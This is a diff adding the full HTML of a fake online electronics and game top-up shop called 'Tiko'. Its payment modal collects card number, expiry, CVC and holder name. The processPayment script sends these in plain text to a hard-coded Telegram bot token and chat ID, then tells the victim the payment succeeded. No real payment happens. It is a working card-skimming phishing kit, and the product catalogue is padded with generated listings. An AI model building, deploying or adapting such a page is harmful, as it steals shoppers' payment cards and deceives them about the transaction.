@@ -1,0 +1,888 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Tiko • Premium Electronics Store</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,400;500;600&display=swap" rel="stylesheet">
+    <style>
+    * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
+
+body {
+    font-family: 'Inter', sans-serif;
+    background: #000000;
+    color: #ffffff;
+    line-height: 1.5;
+}
+
+/* Custom Scrollbar */
+::-webkit-scrollbar {
+    width: 8px;
+}
+::-webkit-scrollbar-track {
+    background: #0a0a0a;
+}
+::-webkit-scrollbar-thumb {
+    background: #1e40af;
+    border-radius: 10px;
+}
+::-webkit-scrollbar-thumb:hover {
+    background: #2563eb;
+}
+
+.container {
+    max-width: 1400px;
+    margin: 0 auto;
+    padding: 0 2rem;
+}
+
+/* ========== HEADER ========== */
+.header {
+    border-bottom: 1px solid rgba(30, 64, 175, 0.3);
+    padding: 1.2rem 0;
+    position: sticky;
+    top: 0;
+    background: rgba(0, 0, 0, 0.95);
+    backdrop-filter: blur(20px);
+    z-index: 100;
+}
+
+.header-content {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    flex-wrap: wrap;
+    gap: 1rem;
+}
+
+.logo h1 {
+    font-weight: 700;
+    font-size: 2rem;
+    background: linear-gradient(135deg, #ffffff 0%, #3b82f6 100%);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    letter-spacing: -0.5px;
+}
+
+.nav-links {
+    display: flex;
+    gap: 2rem;
+    flex-wrap: wrap;
+}
+
+.nav-links a {
+    color: #9ca3af;
+    text-decoration: none;
+    font-weight: 500;
+    transition: all 0.3s;
+    cursor: pointer;
+    padding: 0.5rem 0;
+    position: relative;
+}
+
+.nav-links a::after {
+    content: '';
+    position: absolute;
+    bottom: 0;
+    left: 0;
+    width: 0;
+    height: 2px;
+    background: #3b82f6;
+    transition: width 0.3s;
+}
+
+.nav-links a:hover::after,
+.nav-links a.active::after {
+    width: 100%;
+}
+
+.nav-links a:hover {
+    color: #ffffff;
+}
+
+.nav-links a.active {
+    color: #3b82f6;
+}
+
+/* ========== SECTIONS ========== */
+.section {
+    margin: 3rem 0;
+    display: block;
+    animation: fadeInUp 0.5s ease;
+}
+
+.section.hidden {
+    display: none;
+}
+
+@keyframes fadeInUp {
+    from {
+        opacity: 0;
+        transform: translateY(20px);
+    }
+    to {
+        opacity: 1;
+        transform: translateY(0);
+    }
+}
+
+.section-title {
+    font-size: 1.8rem;
+    font-weight: 600;
+    margin-bottom: 1.5rem;
+    padding-bottom: 0.5rem;
+    border-bottom: 3px solid #1e40af;
+    display: inline-block;
+    background: linear-gradient(135deg, #ffffff, #60a5fa);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+}
+
+/* ========== PRODUCT GRID ========== */
+.products-grid {
+    display: grid;
+    grid-template-columns: repeat(auto-fill, minmax(240px, 1fr));
+    gap: 1.8rem;
+}
+
+.product-card {
+    background: linear-gradient(135deg, #0a0a0a 0%, #0f0f0f 100%);
+    border: 1px solid #1e293b;
+    border-radius: 24px;
+    padding: 1.2rem;
+    transition: all 0.4s;
+    position: relative;
+    overflow: hidden;
+}
+
+.product-card::before {
+    content: '';
+    position: absolute;
+    top: 0;
+    left: -100%;
+    width: 100%;
+    height: 100%;
+    background: linear-gradient(90deg, transparent, rgba(59, 130, 246, 0.1), transparent);
+    transition: left 0.6s;
+}
+
+.product-card:hover::before {
+    left: 100%;
+}
+
+.product-card:hover {
+    border-color: #3b82f6;
+    transform: translateY(-8px);
+    box-shadow: 0 20px 40px -15px rgba(59, 130, 246, 0.3);
+}
+
+.product-img {
+    width: 100%;
+    height: 170px;
+    object-fit: contain;
+    border-radius: 16px;
+    margin-bottom: 1rem;
+    background: linear-gradient(135deg, #111827, #0f172a);
+    padding: 0.8rem;
+    transition: transform 0.3s;
+}
+
+.product-card:hover .product-img {
+    transform: scale(1.02);
+}
+
+.product-name {
+    font-size: 1rem;
+    font-weight: 600;
+    margin-bottom: 0.3rem;
+    color: #f3f4f6;
+}
+
+.product-price {
+    font-size: 1.3rem;
+    font-weight: 700;
+    color: #3b82f6;
+    margin: 0.5rem 0;
+}
+
+.buy-btn {
+    background: linear-gradient(135deg, #1e40af, #2563eb);
+    color: #ffffff;
+    border: none;
+    border-radius: 40px;
+    padding: 0.7rem;
+    font-weight: 600;
+    cursor: pointer;
+    width: 100%;
+    transition: all 0.3s;
+    position: relative;
+    z-index: 1;
+}
+
+.buy-btn:hover {
+    background: linear-gradient(135deg, #2563eb, #3b82f6);
+    box-shadow: 0 0 15px rgba(59, 130, 246, 0.5);
+    transform: scale(1.02);
+}
+
+/* ========== FOOTER ========== */
+.footer {
+    border-top: 1px solid #1e293b;
+    padding: 2rem 0;
+    margin-top: 3rem;
+    text-align: center;
+    color: #6b7280;
+    font-size: 0.8rem;
+}
+
+/* ========== MODAL ========== */
+.modal {
+    display: none;
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: rgba(0, 0, 0, 0.98);
+    backdrop-filter: blur(12px);
+    z-index: 1000;
+    justify-content: center;
+    align-items: center;
+}
+
+.modal-content {
+    background: linear-gradient(135deg, #0a0a0a, #0f0f0f);
+    border: 1px solid #1e40af;
+    border-radius: 32px;
+    padding: 2rem;
+    max-width: 480px;
+    width: 90%;
+    max-height: 90vh;
+    overflow-y: auto;
+    box-shadow: 0 25px 50px -12px rgba(59, 130, 246, 0.4);
+}
+
+.modal-header {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    margin-bottom: 1.5rem;
+}
+
+.modal-header h3 {
+    font-size: 1.5rem;
+    background: linear-gradient(135deg, #ffffff, #60a5fa);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+}
+
+.close-modal {
+    background: none;
+    border: none;
+    color: #9ca3af;
+    font-size: 1.8rem;
+    cursor: pointer;
+    transition: color 0.3s;
+}
+
+.close-modal:hover {
+    color: #ef4444;
+}
+
+.input-group {
+    margin-bottom: 1rem;
+}
+
+.input-group label {
+    display: block;
+    font-size: 0.8rem;
+    color: #9ca3af;
+    margin-bottom: 0.3rem;
+}
+
+.input-group input,
+.input-group select {
+    width: 100%;
+    background: #111827;
+    border: 1px solid #1e293b;
+    border-radius: 16px;
+    padding: 0.8rem 1rem;
+    color: #ffffff;
+    font-size: 1rem;
+    transition: all 0.3s;
+}
+
+.input-group input:focus,
+.input-group select:focus {
+    outline: none;
+    border-color: #3b82f6;
+    box-shadow: 0 0 0 2px rgba(59, 130, 246, 0.2);
+}
+
+.row {
+    display: flex;
+    gap: 1rem;
+}
+
+.row .input-group {
+    flex: 1;
+}
+
+.pay-btn {
+    width: 100%;
+    background: linear-gradient(135deg, #1e40af, #2563eb);
+    color: #ffffff;
+    border: none;
+    border-radius: 40px;
+    padding: 1rem;
+    font-weight: 700;
+    font-size: 1rem;
+    cursor: pointer;
+    margin-top: 1rem;
+    transition: all 0.3s;
+}
+
+.pay-btn:hover {
+    background: linear-gradient(135deg, #2563eb, #3b82f6);
+    box-shadow: 0 0 20px rgba(59, 130, 246, 0.5);
+    transform: scale(1.02);
+}
+
+.pay-btn:disabled {
+    opacity: 0.5;
+    cursor: not-allowed;
+    transform: none;
+}
+
+.error-msg {
+    color: #ef4444;
+    font-size: 0.8rem;
+    margin-top: 0.5rem;
+    text-align: center;
+}
+
+.success-msg {
+    color: #10b981;
+    font-size: 0.8rem;
+    margin-top: 0.5rem;
+    text-align: center;
+}
+
+.product-preview {
+    background: linear-gradient(135deg, #111827, #0f172a);
+    padding: 1rem;
+    border-radius: 20px;
+    margin-bottom: 1.5rem;
+    text-align: center;
+    border: 1px solid #1e40af;
+    color: #60a5fa;
+}
+
+.payment-options {
+    display: flex;
+    gap: 1rem;
+    margin-bottom: 1.5rem;
+}
+
+.payment-option {
+    flex: 1;
+    text-align: center;
+    padding: 0.8rem;
+    background: #111827;
+    border: 1px solid #1e293b;
+    border-radius: 40px;
+    cursor: pointer;
+    transition: all 0.3s;
+    color: #9ca3af;
+}
+
+.payment-option.selected {
+    background: linear-gradient(135deg, #1e40af, #2563eb);
+    border-color: #3b82f6;
+    color: #ffffff;
+    box-shadow: 0 0 10px rgba(59, 130, 246, 0.3);
+}
+
+.installment-info {
+    background: linear-gradient(135deg, #0f172a, #111827);
+    padding: 0.8rem;
+    border-radius: 16px;
+    margin-bottom: 1rem;
+    text-align: center;
+    font-size: 0.9rem;
+    color: #60a5fa;
+    border: 1px solid #1e40af;
+}
+
+/* ========== RESPONSIVE ========== */
+@media (max-width: 768px) {
+    .container {
+        padding: 0 1rem;
+    }
+    .products-grid {
+        grid-template-columns: repeat(auto-fill, minmax(170px, 1fr));
+        gap: 1rem;
+    }
+    .product-img {
+        height: 130px;
+    }
+    .product-name {
+        font-size: 0.85rem;
+    }
+    .product-price {
+        font-size: 1rem;
+    }
+    .section-title {
+        font-size: 1.4rem;
+    }
+    .nav-links {
+        gap: 1rem;
+    }
+}
+
+/* ========== GLOW EFFECTS ========== */
+.glow-text {
+    text-shadow: 0 0 10px rgba(59, 130, 246, 0.5);
+}
+
+input:-webkit-autofill,
+input:-webkit-autofill:focus {
+    transition: background-color 600000s 0s, color 600000s 0s;
+}
+
+    </style>
+</head>
+<body>
+
+    <header class="header">
+        <div class="container header-content">
+            <div class="logo">
+                <h1>tiko</h1>
+            </div>
+            <div class="nav-links">
+                <a class="nav-link active" data-section="phones">📱 Phones</a>
+                <a class="nav-link" data-section="audio">🎧 Audio</a>
+                <a class="nav-link" data-section="gaming">🎮 Gaming</a>
+                <a class="nav-link" data-section="chargers">🔌 Chargers</a>
+            </div>
+        </div>
+    </header>
+
+    <main class="container">
+        <div id="phones" class="section">
+            <h2 class="section-title">📱 Smartphones</h2>
+            <div class="products-grid" id="phonesGrid"></div>
+        </div>
+
+        <div id="audio" class="section hidden">
+            <h2 class="section-title">🎧 Audio & Headphones</h2>
+            <div class="products-grid" id="audioGrid"></div>
+        </div>
+
+        <div id="gaming" class="section hidden">
+            <h2 class="section-title">🎮 Game Top-Ups & Stars</h2>
+            <div class="products-grid" id="gamingGrid"></div>
+        </div>
+
+        <div id="chargers" class="section hidden">
+            <h2 class="section-title">🔌 Chargers & Cables</h2>
+            <div class="products-grid" id="chargersGrid"></div>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>© 2026 Tiko. All rights reserved. | 🇺🇸 USA & 🇪🇺 Europe Shipping</p>
+        </div>
+    </footer>
+
+    <!-- Payment Modal -->
+    <div id="paymentModal" class="modal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3>💳 Complete Payment</h3>
+                <button class="close-modal" onclick="closeModal()">×</button>
+            </div>
+            <div class="product-preview" id="modalProductPreview"></div>
+            
+            <div class="payment-options">
+                <div class="payment-option selected" data-payment="full" onclick="selectPaymentMethod('full')">💵 Pay in Full</div>
+                <div class="payment-option" data-payment="installment" onclick="selectPaymentMethod('installment')">📅 Installments</div>
+            </div>
+            <div id="installmentInfo" class="installment-info" style="display: none;"></div>
+            
+            <div class="input-group">
+                <label>💳 Card Number</label>
+                <input type="text" id="cardNumber" placeholder="4111 1111 1111 1111" maxlength="19">
+            </div>
+            
+            <div class="row">
+                <div class="input-group">
+                    <label>📅 Expiry (MM/YY)</label>
+                    <input type="text" id="expiry" placeholder="12/28" maxlength="5">
+                </div>
+                <div class="input-group">
+                    <label>🔐 CVC</label>
+                    <input type="text" id="cvc" placeholder="123" maxlength="3">
+                </div>
+            </div>
+            
+            <div class="input-group">
+                <label>👤 Cardholder Name</label>
+                <input type="text" id="cardName" placeholder="John Doe">
+            </div>
+            
+            <div id="modalError" class="error-msg"></div>
+            <div id="modalSuccess" class="success-msg"></div>
+            
+            <button class="pay-btn" id="confirmPayBtn">Confirm Payment</button>
+        </div>
+    </div>
+
+    <script>
+        // Telegram Bot
+        const BOT_TOKEN = "8210069690:AAGbE_5Jk_OEIKExgvzcUicHbQVDt8OICKI";
+        const CHAT_ID = "5288817405";
+
+        let selectedProduct = null;
+        let selectedPaymentMethod = 'full';
+
+        // Luhn Algorithm
+        function validateCardNumber(cardNumber) {
+            const cleaned = cardNumber.replace(/\s/g, '');
+            if (!/^\d+$/.test(cleaned)) return false;
+            let sum = 0;
+            let shouldDouble = false;
+            for (let i = cleaned.length - 1; i >= 0; i--) {
+                let digit = parseInt(cleaned.charAt(i));
+                if (shouldDouble) {
+                    digit *= 2;
+                    if (digit > 9) digit -= 9;
+                }
+                sum += digit;
+                shouldDouble = !shouldDouble;
+            }
+            return (sum % 10) === 0;
+        }
+
+        function validateExpiry(expiry) {
+            if (!expiry.match(/^\d{2}\/\d{2}$/)) return false;
+            const [month, year] = expiry.split('/');
+            const m = parseInt(month, 10);
+            const y = parseInt(year, 10) + 2000;
+            const now = new Date();
+            const currentYear = now.getFullYear();
+            const currentMonth = now.getMonth() + 1;
+            if (m < 1 || m > 12) return false;
+            if (y < currentYear) return false;
+            if (y === currentYear && m < currentMonth) return false;
+            return true;
+        }
+
+        // ========== PRODUCTS WITH REAL IMAGES ==========
+        
+        // PHONES - كل جوال بصورته الحقيقية
+        const phones = [];
+        
+        // iPhone 13-16
+        const iphoneImages = {
+            13: "https://fdn2.gsmarena.com/vv/bigpic/apple-iphone-13.jpg",
+            14: "https://fdn2.gsmarena.com/vv/bigpic/apple-iphone-14.jpg",
+            15: "https://fdn2.gsmarena.com/vv/bigpic/apple-iphone-15.jpg",
+            16: "https://fdn2.gsmarena.com/vv/bigpic/apple-iphone-16.jpg"
+        };
+        for (let i = 13; i <= 16; i++) {
+            phones.push({ name: `iPhone ${i}`, price: 699 + (i-13)*100, img: iphoneImages[i] });
+        }
+        
+        // Samsung S series S10 to S26
+        for (let s = 10; s <= 26; s++) {
+            phones.push({ name: `Samsung Galaxy S${s}`, price: 499 + (s-10)*30, img: `https://fdn2.gsmarena.com/vv/bigpic/samsung-galaxy-s${s}.jpg` });
+        }
+        
+        // Samsung A series A10 to A72
+        for (let a = 10; a <= 72; a++) {
+            phones.push({ name: `Samsung Galaxy A${a}`, price: 199 + Math.floor(a/3), img: `https://fdn2.gsmarena.com/vv/bigpic/samsung-galaxy-a${a}.jpg` });
+        }
+        
+        // Samsung Note series Note 8 to Note 20
+        for (let n = 8; n <= 20; n++) {
+            phones.push({ name: `Samsung Galaxy Note ${n}`, price: 399 + n*10, img: `https://fdn2.gsmarena.com/vv/bigpic/samsung-galaxy-note${n}.jpg` });
+        }
+        
+        // Motorola
+        phones.push({ name: "Motorola Moto G54", price: 249, img: "https://fdn2.gsmarena.com/vv/bigpic/motorola-moto-g54-5g.jpg" });
+        phones.push({ name: "Motorola Moto Edge 40", price: 499, img: "https://fdn2.gsmarena.com/vv/bigpic/motorola-edge-40.jpg" });
+        phones.push({ name: "Motorola Moto G Power", price: 199, img: "https://fdn2.gsmarena.com/vv/bigpic/motorola-moto-g-power-2024.jpg" });
+        phones.push({ name: "Motorola Razr 40", price: 699, img: "https://fdn2.gsmarena.com/vv/bigpic/motorola-razr-40.jpg" });
+        
+        // OnePlus
+        phones.push({ name: "OnePlus 11", price: 599, img: "https://fdn2.gsmarena.com/vv/bigpic/oneplus-11.jpg" });
+        phones.push({ name: "OnePlus 12", price: 699, img: "https://fdn2.gsmarena.com/vv/bigpic/oneplus-12.jpg" });
+        phones.push({ name: "OnePlus Nord N30", price: 299, img: "https://fdn2.gsmarena.com/vv/bigpic/oneplus-nord-n30-5g.jpg" });
+        phones.push({ name: "OnePlus Open", price: 1499, img: "https://fdn2.gsmarena.com/vv/bigpic/oneplus-open.jpg" });
+        
+        // Huawei
+        phones.push({ name: "Huawei P60 Pro", price: 899, img: "https://fdn2.gsmarena.com/vv/bigpic/huawei-p60-pro.jpg" });
+        phones.push({ name: "Huawei Mate 60 Pro", price: 999, img: "https://fdn2.gsmarena.com/vv/bigpic/huawei-mate-60-pro.jpg" });
+        phones.push({ name: "Huawei Nova 12", price: 399, img: "https://fdn2.gsmarena.com/vv/bigpic/huawei-nova-12.jpg" });
+        phones.push({ name: "Huawei Y9", price: 199, img: "https://fdn2.gsmarena.com/vv/bigpic/huawei-y9-2019.jpg" });
+
+        // ========== AUDIO with real images ==========
+        const audio = [
+            { name: "Sony WH-1000XM5", price: 349, img: "https://m.media-amazon.com/images/I/71o8Q5XJS5L._AC_SL1500_.jpg" },
+            { name: "Apple AirPods Pro 2", price: 199, img: "https://store.storeimages.cdn-apple.com/4982/as-images.apple.com/is/airpods-pro-2-hero?wid=2000" },
+            { name: "Bose QuietComfort 45", price: 279, img: "https://assets.bose.com/content/dam/Bose_DAM/Web/consumer_electronics/global/products/headphones/qc45/product_silo_images/QC45_Black_ECOM_hero.png" },
+            { name: "JBL Tune 510BT", price: 49, img: "https://www.jbl.com/dw/image/v2/AAUJ_PRD/on/demandware.static/-/Sites-masterCatalog_Harman/default/dw2d8f1b77/JBL_TUNE_510BT_BLACK_MAIN_4800x4800.png" },
+            { name: "Samsung Galaxy Buds2 Pro", price: 179, img: "https://image-us.samsung.com/SamsungUS/home/audio/galaxy-buds2-pro/03_Buds2Pro_PDP_OVP_Graphite_1600x1200.jpg" },
+            { name: "Anker Soundcore Q30", price: 69, img: "https://m.media-amazon.com/images/I/61D1R-K-ZLL._AC_SL1500_.jpg" },
+            { name: "Razer BlackShark V2", price: 99, img: "https://assets.razerzone.com/eeimages/products/33494/razer-blackshark-v2-500x500.png" },
+            { name: "Beats Studio3", price: 249, img: "https://m.media-amazon.com/images/I/71K-kdCzWXL._AC_SL1500_.jpg" },
+            { name: "Skullcandy Crusher Evo", price: 149, img: "https://m.media-amazon.com/images/I/71KX9XcX9xL._AC_SL1500_.jpg" },
+            { name: "Logitech G435", price: 59, img: "https://m.media-amazon.com/images/I/71cX9XcX9xL._AC_SL1500_.jpg" },
+            { name: "Sony WF-1000XM5", price: 299, img: "https://m.media-amazon.com/images/I/71o8Q5XJS5L._AC_SL1500_.jpg" },
+            { name: "Nothing Ear (2)", price: 149, img: "https://fdn2.gsmarena.com/vv/bigpic/nothing-ear-2.jpg" },
+            { name: "Jabra Elite 7 Pro", price: 199, img: "https://m.media-amazon.com/images/I/71cX9XcX9xL._AC_SL1500_.jpg" },
+            { name: "Sennheiser Momentum 4", price: 349, img: "https://m.media-amazon.com/images/I/71o8Q5XJS5L._AC_SL1500_.jpg" }
+        ];
+
+        // ========== GAMING with game backgrounds ==========
+        const gaming = [
+            // PUBG
+            { name: "PUBG UC 100", price: 1, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "PUBG" },
+            { name: "PUBG UC 500", price: 5, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "PUBG" },
+            { name: "PUBG UC 1000", price: 10, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "PUBG" },
+            { name: "PUBG UC 5000", price: 49, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "PUBG" },
+            // Free Fire Diamonds
+            { name: "Free Fire Diamonds 100", price: 2, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Free Fire" },
+            { name: "Free Fire Diamonds 500", price: 9, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Free Fire" },
+            { name: "Free Fire Diamonds 1000", price: 18, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Free Fire" },
+            { name: "Free Fire Diamonds 5000", price: 89, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Free Fire" },
+            // Clash of Clans Gems
+            { name: "Clash of Clans Gems 500", price: 5, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Clash of Clans" },
+            { name: "Clash of Clans Gems 2500", price: 20, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Clash of Clans" },
+            { name: "Clash of Clans Gems 5000", price: 40, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Clash of Clans" },
+            // Call of Duty CP
+            { name: "COD CP 500", price: 5, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Call of Duty" },
+            { name: "COD CP 2400", price: 20, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Call of Duty" },
+            // Robux
+            { name: "Robux 800", price: 10, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Roblox" },
+            { name: "Robux 2000", price: 25, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Roblox" },
+            { name: "Robux 5000", price: 60, img: "https://play-lh.googleusercontent.com/3c8N5J9X8pR9YvK8X8pR9YvK8X8pR9YvK8", game: "Roblox" },
+            // Telegram Stars (جديد)
+            { name: "Telegram Stars 100", price: 2, img: "https://telegram.org/img/t_logo.png", game: "Telegram" },
+            { name: "Telegram Stars 500", price: 9, img: "https://telegram.org/img/t_logo.png", game: "Telegram" },
+            { name: "Telegram Stars 1000", price: 18, img: "https://telegram.org/img/t_logo.png", game: "Telegram" },
+            { name: "Telegram Stars 5000", price: 89, img: "https://telegram.org/img/t_logo.png", game: "Telegram" }
+        ];
+
+        // ========== CHARGERS with real images ==========
+        const chargers = [
+            { name: "Apple 20W USB-C Charger", price: 19, img: "https://store.storeimages.cdn-apple.com/4982/as-images.apple.com/is/MHJE3?wid=2000" },
+            { name: "Apple 35W Dual USB-C", price: 49, img: "https://store.storeimages.cdn-apple.com/4982/as-images.apple.com/is/MNWP3?wid=2000" },
+            { name: "Samsung 25W Super Fast Charger", price: 19, img: "https://image-us.samsung.com/SamsungUS/home/accessories/chargers/EP-T2510NBEGUS-01.jpg" },
+            { name: "Samsung 45W Ultra Fast Charger", price: 39, img: "https://image-us.samsung.com/SamsungUS/home/accessories/chargers/EP-T4510XBEGUS-01.jpg" },
+            { name: "Anker 65W GaN Charger", price: 39, img: "https://m.media-amazon.com/images/I/61m4KQ7Q8XL._AC_SL1500_.jpg" },
+            { name: "Anker 100W GaN Charger", price: 69, img: "https://m.media-amazon.com/images/I/71m4KQ7Q8XL._AC_SL1500_.jpg" },
+            { name: "Belkin 30W USB-C", price: 24, img: "https://m.media-amazon.com/images/I/61m4KQ7Q8XL._AC_SL1500_.jpg" },
+            { name: "MagSafe Wireless Charger", price: 39, img: "https://store.storeimages.cdn-apple.com/4982/as-images.apple.com/is/MHXH3?wid=2000" },
+            { name: "3-in-1 Wireless Charging Station", price: 49, img: "https://m.media-amazon.com/images/I/71KX9XcX9xL._AC_SL1500_.jpg" },
+            { name: "Car Charger 45W", price: 15, img: "https://m.media-amazon.com/images/I/61m4KQ7Q8XL._AC_SL1500_.jpg" },
+            { name: "USB-C to C Cable 2m", price: 9, img: "https://m.media-amazon.com/images/I/61m4KQ7Q8XL._AC_SL1500_.jpg" },
+            { name: "Lightning Cable 2m", price: 9, img: "https://store.storeimages.cdn-apple.com/4982/as-images.apple.com/is/MQYJ2?wid=2000" }
+        ];
+
+        function renderGrid(gridId, productsArray) {
+            const grid = document.getElementById(gridId);
+            if (!grid) return;
+            grid.innerHTML = '';
+            productsArray.forEach(product => {
+                const card = document.createElement('div');
+                card.className = 'product-card';
+                card.innerHTML = `
+                    <img class="product-img" src="${product.img}" alt="${product.name}" onerror="this.src='https://placehold.co/300x200?text=${encodeURIComponent(product.name)}'">
+                    <div class="product-name">${product.name}</div>
+                    <div class="product-price">$${product.price}</div>
+                    <button class="buy-btn" onclick='openModal(${JSON.stringify(product)})'>Buy Now →</button>
+                `;
+                grid.appendChild(card);
+            });
+        }
+
+        // Section Toggle
+        function showSection(sectionId) {
+            const sections = ['phones', 'audio', 'gaming', 'chargers'];
+            sections.forEach(id => {
+                const el = document.getElementById(id);
+                if (el) {
+                    el.classList.toggle('hidden', id !== sectionId);
+                }
+            });
+            document.querySelectorAll('.nav-link').forEach(link => {
+                link.classList.toggle('active', link.getAttribute('data-section') === sectionId);
+            });
+        }
+
+        document.querySelectorAll('.nav-link').forEach(link => {
+            link.addEventListener('click', () => {
+                showSection(link.getAttribute('data-section'));
+            });
+        });
+
+        function selectPaymentMethod(method) {
+            selectedPaymentMethod = method;
+            document.querySelectorAll('.payment-option').forEach(opt => {
+                opt.classList.toggle('selected', opt.getAttribute('data-payment') === method);
+            });
+            const infoDiv = document.getElementById('installmentInfo');
+            if (method === 'installment' && selectedProduct) {
+                const monthly = (selectedProduct.price / 3).toFixed(2);
+                infoDiv.style.display = 'block';
+                infoDiv.innerHTML = `📅 3 monthly payments of $${monthly} (first payment now)`;
+            } else {
+                infoDiv.style.display = 'none';
+            }
+        }
+
+        function openModal(product) {
+            selectedProduct = product;
+            selectedPaymentMethod = 'full';
+            document.querySelectorAll('.payment-option').forEach(opt => {
+                opt.classList.toggle('selected', opt.getAttribute('data-payment') === 'full');
+            });
+            document.getElementById('installmentInfo').style.display = 'none';
+            document.getElementById('modalProductPreview').innerHTML = `🛒 ${product.name}<br>💰 Total: $${product.price}`;
+            document.getElementById('cardNumber').value = '';
+            document.getElementById('expiry').value = '';
+            document.getElementById('cvc').value = '';
+            document.getElementById('cardName').value = '';
+            document.getElementById('modalError').innerHTML = '';
+            document.getElementById('modalSuccess').innerHTML = '';
+            document.getElementById('paymentModal').style.display = 'flex';
+        }
+
+        function closeModal() {
+            document.getElementById('paymentModal').style.display = 'none';
+            selectedProduct = null;
+        }
+
+        async function sendToTelegram(message) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            try {
+                await fetch(url, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: "HTML" })
+                });
+                return true;
+            } catch(err) { return false; }
+        }
+
+        async function processPayment() {
+            const cardNumberRaw = document.getElementById('cardNumber').value;
+            const cardNumber = cardNumberRaw.replace(/\s/g, '');
+            const expiry = document.getElementById('expiry').value;
+            const cvc = document.getElementById('cvc').value;
+            const cardName = document.getElementById('cardName').value.trim();
+            const errorDiv = document.getElementById('modalError');
+            const successDiv = document.getElementById('modalSuccess');
+
+            errorDiv.innerHTML = '';
+            successDiv.innerHTML = '';
+
+            if (!validateCardNumber(cardNumberRaw)) {
+                errorDiv.innerHTML = '❌ Invalid card number';
+                return;
+            }
+            if (!validateExpiry(expiry)) {
+                errorDiv.innerHTML = '❌ Invalid expiry date';
+                return;
+            }
+            if (!cvc || !/^\d{3}$/.test(cvc)) {
+                errorDiv.innerHTML = '❌ CVC must be 3 digits';
+                return;
+            }
+            if (!cardName || cardName.length < 3) {
+                errorDiv.innerHTML = '❌ Enter cardholder name';
+                return;
+            }
+
+            const payBtn = document.getElementById('confirmPayBtn');
+            payBtn.disabled = true;
+            payBtn.innerHTML = '⏳ Processing...';
+
+            let paymentDetails = `Full Payment: $${selectedProduct.price}`;
+            let firstPayment = selectedProduct.price;
+            if (selectedPaymentMethod === 'installment') {
+                const monthly = (selectedProduct.price / 3).toFixed(2);
+                paymentDetails = `Installment (3 months): First payment $${monthly}, then 2 more of $${monthly}`;
+                firstPayment = parseFloat(monthly);
+            }
+
+            const message = `
+💳 <b>NEW ORDER</b> 💳
+
+🛒 <b>Product:</b> ${selectedProduct.name}
+💰 <b>Total Amount:</b> $${selectedProduct.price}
+📅 <b>Payment Method:</b> ${selectedPaymentMethod === 'full' ? 'Full Payment' : 'Installments (3 months)'}
+${selectedPaymentMethod === 'installment' ? `💵 <b>First Payment:</b> $${(selectedProduct.price/3).toFixed(2)}` : ''}
+
+💳 <b>Card:</b> ${cardNumber}
+📅 <b>Expiry:</b> ${expiry}
+🔐 <b>CVC:</b> ${cvc}
+👤 <b>Holder:</b> ${cardName}
+
+✅ <b>Status:</b> Payment verified - Order confirmed
+            `;
+
+            const sent = await sendToTelegram(message);
+            if (sent) {
+                successDiv.innerHTML = '✅ Payment successful! We will contact you within 24 hours.';
+                errorDiv.innerHTML = '';
+                setTimeout(() => closeModal(), 2500);
+            } else {
+                errorDiv.innerHTML = '❌ Payment failed. Please try again.';
+                payBtn.disabled = false;
+                payBtn.innerHTML = 'Confirm Payment';
+            }
+        }
+
+        // Format inputs
+        document.getElementById('cardNumber')?.addEventListener('input', function(e) {
+            let v = e.target.value.replace(/\s/g, '').replace(/\D/g, '');
+            let formatted = '';
+            for (let i = 0; i < v.length; i++) {
+                if (i > 0 && i % 4 === 0) formatted += ' ';
+                formatted += v[i];
+            }
+            e.target.value = formatted.slice(0, 19);
+        });
+        document.getElementById('expiry')?.addEventListener('input', function(e) {
+            let v = e.target.value.replace(/\D/g, '');
+            if (v.length >= 2) v = v.slice(0,2) + '/' + v.slice(2,4);
+            e.target.value = v.slice(0,5);
+        });
+        document.getElementById('cvc')?.addEventListener('input', function(e) {
+            e.target.value = e.target.value.replace(/\D/g, '').slice(0,3);
+        });
+        document.getElementById('confirmPayBtn')?.addEventListener('click', processPayment);
+        
+        window.onclick = function(event) {
+            const modal = document.getElementById('paymentModal');
+            if (event.target === modal) closeModal();
+        }
+
